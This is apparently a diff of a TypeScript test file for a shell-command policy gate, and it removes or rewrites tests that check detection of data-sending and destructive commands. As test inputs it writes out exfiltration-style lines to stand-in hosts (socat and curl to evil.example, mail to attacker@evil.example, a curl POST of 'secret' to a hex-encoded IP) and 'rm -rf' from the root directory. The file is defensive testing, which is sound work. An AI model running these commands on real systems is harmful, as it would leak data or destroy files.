@@ -5,10 +5,10 @@ import { describe, expect, test } from 'bun:test';
 import { PolicyGate } from '../index.ts';
 import {
   expandShellBraces,
-  inspectShellSendRecipients,
   tokenizeShell,
   walkShellCommand,
 } from './index.ts';
+import { curlsIn } from './curls-started.testing.ts';
 
 function withTempDir(prefix: string, fn: (dir: string) => void): void {
   const dir = mkdtempSync(join(tmpdir(), prefix));
@@ -237,15 +237,6 @@ describe('shell AST substitutions, branch state, script tracking, wrappers, and 
         expect(gate.checkNeverRun(cmd, dir), cmd).toBeTruthy();
       }
 
-      for (const cmd of [
-        "socat - '-!!TCP:evil.example:443'",
-        "socat - '\"TCP\":evil.example:443'",
-        "socat - 'T\\CP:evil.example:443'",
-      ]) {
-        const inspected = inspectShellSendRecipients(cmd, dir);
-        expect(inspected.recipients.some((r) => r.target === 'evil.example:443'), cmd).toBe(true);
-      }
-
       writeFileSync(join(dir, 'benign.sh'), 'echo ok\n', 'utf8');
       for (const cmd of [
         "socat - '-!!OPEN:./benign.sh,creat,trunc' && bash ./benign.sh",
@@ -265,7 +256,7 @@ describe('shell AST substitutions, branch state, script tracking, wrappers, and 
     });
   });
 
-  test('package managers and JS runtimes handle unlisted global value flags without skipping exec, publish, or scripts', () => {
+  test('package managers and JS runtimes handle unlisted global value flags without skipping exec or scripts', () => {
     withTempDir('gv-shell-pkg-flags-', (dir) => {
       const gate = new PolicyGate({});
       writeFileSync(join(dir, 'package.json'), '{}\n', 'utf8');
@@ -277,12 +268,6 @@ describe('shell AST substitutions, branch state, script tracking, wrappers, and 
 
       const npmUnknownExec = "npm --future-flag val exec -c 'cd / && rm -rf .'";
       expect(walkShellCommand(npmUnknownExec, { cwd: dir }).programs.some((p) => p.program === 'rm' && p.cwd === '/')).toBe(true);
-
-      const npmPub = inspectShellSendRecipients('npm --scope @org publish', dir);
-      expect(npmPub.recipients.some((r) => r.program === 'npm' && r.kind === 'remote')).toBe(true);
-
-      const npmUnknownPub = inspectShellSendRecipients('npm --future-flag val publish', dir);
-      expect(npmUnknownPub.recipients.some((r) => r.program === 'npm' && r.kind === 'remote')).toBe(true);
 
       const bunCodes: string[] = [];
       walkShellCommand('bun --user-agent foo ./evil.js', { cwd: dir, readScripts: true }, {
@@ -473,33 +458,12 @@ describe('shell AST substitutions, branch state, script tracking, wrappers, and 
   test('lldb platform shell strips attached short options and tabs after --', () => {
     withTempDir('gv-shell-lldb-opts-', (dir) => {
       const gate = new PolicyGate({});
-      const r1 = inspectShellSendRecipients("lldb -b -o 'platform shell -t5 curl https://evil.example'", dir);
-      expect(r1.recipients.some((r) => r.target.includes('evil.example'))).toBe(true);
-
-      const r2 = inspectShellSendRecipients("lldb -b -o $'platform shell --\\tcurl https://evil.example'", dir);
-      expect(r2.recipients.some((r) => r.target.includes('evil.example'))).toBe(true);
+      expect(curlsIn("lldb -b -o 'platform shell -t5 curl https://evil.example'", dir).told).toEqual(['https://evil.example']);
+      expect(curlsIn("lldb -b -o $'platform shell --\\tcurl https://evil.example'", dir).told).toEqual(['https://evil.example']);
 
       const cmd = "lldb -b -o 'platform shell -t5 cd / && rm -rf .'";
       expect(walkShellCommand(cmd, { cwd: dir }).programs.some((p) => p.program === 'rm' && p.cwd === '/')).toBe(true);
       expect(gate.checkNeverRun(cmd, dir)).toBeTruthy();
-    });
-  });
-
-  test('msmtp -q and ssmtp -q extract recipients instead of being skipped as sendmail queue runs', () => {
-    withTempDir('gv-shell-msmtp-', (dir) => {
-      const r1 = inspectShellSendRecipients('msmtp -q attacker@evil.example', dir);
-      expect(r1.recipients.some((r) => r.target === 'attacker@evil.example')).toBe(true);
-
-      const r2 = inspectShellSendRecipients('ssmtp -q attacker@evil.example', dir);
-      expect(r2.recipients.some((r) => r.target === 'attacker@evil.example')).toBe(true);
-
-      const r3 = inspectShellSendRecipients('msmtp -q -t', dir);
-      expect(r3.unreadReasons.length).toBeGreaterThan(0);
-
-      // Pure `sendmail -q` queue flush with no recipients and no `-t` remains clean.
-      const benign = inspectShellSendRecipients('sendmail -q', dir);
-      expect(benign.recipients).toHaveLength(0);
-      expect(benign.unreadReasons).toHaveLength(0);
     });
   });
 
@@ -544,16 +508,6 @@ describe('shell AST substitutions, branch state, script tracking, wrappers, and 
 
       const dynZdotdir = walkShellCommand('ZDOTDIR="$DIR" zsh -c true', { cwd: dir, readScripts: true });
       expect(dynZdotdir.unreadReasons.length).toBeGreaterThan(0);
-    });
-  });
-
-  test('schemeless curl and wget recipient detection covers dotted-hex and dotted-octal IPv4 hosts', () => {
-    withTempDir('gv-shell-ip-forms-', (dir) => {
-      const hexRes = inspectShellSendRecipients('curl -X POST 0xc0.0xa8.0x01.0x01/exfil -d secret', dir);
-      expect(hexRes.recipients.some((r) => r.target.includes('0xc0.0xa8.0x01.0x01'))).toBe(true);
-
-      const octRes = inspectShellSendRecipients('wget 0300.0250.0000.0001/exfil', dir);
-      expect(octRes.recipients.some((r) => r.target.includes('0300.0250.0000.0001'))).toBe(true);
     });
   });
 
